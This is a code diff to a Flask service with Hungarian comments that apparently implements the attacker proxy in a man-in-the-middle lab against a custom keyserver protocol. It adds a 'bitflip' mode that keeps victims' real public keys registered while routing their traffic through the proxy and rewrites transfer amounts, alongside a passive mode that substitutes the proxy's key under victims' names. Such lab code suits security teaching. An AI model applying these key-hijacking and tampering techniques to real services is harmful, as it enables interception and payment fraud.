@@ -40,7 +40,9 @@ def create_app() -> Flask:
             env = parse_envelope(request.get_json(silent=True))
         except ValueError:
             return jsonify({"error": "bad request"}), 400
-        threading.Thread(target=core.handle, args=(env,), daemon=True).start()
+        # szinkron feldolgozas: a kezdemenyezo blokkol minden kuldesnel, igy a
+        # transfer determinisztikusan az elso msg (a tovabbitas gyors 202-t kap)
+        core.handle(env)
         return jsonify({"status": "accepted"}), 202
 
     @app.post("/control/attack")
@@ -52,12 +54,15 @@ def create_app() -> Flask:
         mode = body.get("mode", "passive")
         # 1) elkapjuk az aldozatok valodi rekordjat, mielott felulirnank
         real = {v: httpio.lookup(keyserver, v) for v in victims}
-        # 2) felulirjuk: proxy URL + proxy pubkulcs az aldozatok neve ala
-        proxy_pub = pub_to_wire(priv.publickey())
-        for v in victims:
-            httpio.register(keyserver, v, state["public_url"], proxy_pub)
         if mode == "passive":
+            proxy_pub = pub_to_wire(priv.publickey())
+            for v in victims:
+                httpio.register(keyserver, v, state["public_url"], proxy_pub)
             core.configure_passive(real)
+        elif mode == "bitflip":
+            for v in victims:   # VALODI pubkulcs vissza: a kulcscseret nem latjuk
+                httpio.register(keyserver, v, state["public_url"], real[v]["pubkey"])
+            core.configure_bitflip(real, body["original_amount"], body["target_amount"])
         log.event(None, f"attack mode={mode} victims={victims}")
         return jsonify({"status": "attacking"}), 200
 
